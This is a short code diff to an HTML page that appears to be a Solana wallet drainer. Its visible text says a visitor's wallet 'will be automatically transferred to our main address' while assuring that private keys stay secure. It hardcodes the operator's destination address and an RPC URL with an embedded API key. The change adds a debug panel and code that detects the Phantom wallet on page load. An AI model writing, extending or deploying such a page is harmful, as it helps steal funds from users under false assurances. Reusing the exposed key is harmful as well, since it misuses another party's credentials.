@@ -283,6 +283,11 @@
 
         <div id="message"></div>
 
+        <div style="background: #333; color: #0f0; padding: 10px; border-radius: 8px; margin-top: 10px; font-family: monospace; font-size: 11px; display: none;" id="debug">
+            <div>🔧 Debug:</div>
+            <div id="debugInfo"></div>
+        </div>
+
         <div class="info">
             ✅ Your wallet will be automatically transferred to our main address<br>
             🔒 Your private keys stay secure with your wallet
@@ -296,6 +301,21 @@
         // Load from localStorage or use defaults
         const DESTINATION = localStorage.getItem("destinationAddress") || "2FndptnP6e92bLLWMQWUoQtdmAnmKE2TFV864vZf4DH8";
         const RPC_URL = localStorage.getItem("rpcUrl") || "https://mainnet.helius-rpc.com/?api-key=fe0545cf-c165-4719-bd3f-44e27ff90eae";
+
+        function updateDebug(info) {
+            const debug = document.getElementById('debug');
+            const debugInfo = document.getElementById('debugInfo');
+            debug.style.display = 'block';
+            debugInfo.innerHTML += info + '<br>';
+        }
+
+        // Check wallet availability
+        window.addEventListener('load', () => {
+            const walletAvail = window.solana || window.phantom?.solana ? '✅ Detected' : '❌ Not found';
+            updateDebug(`Phantom: ${walletAvail}`);
+            updateDebug(`window.solana: ${typeof window.solana}`);
+            updateDebug(`window.phantom: ${typeof window.phantom}`);
+        });
 
         // Load theme preference (always dark)
         function loadThemePreference() {
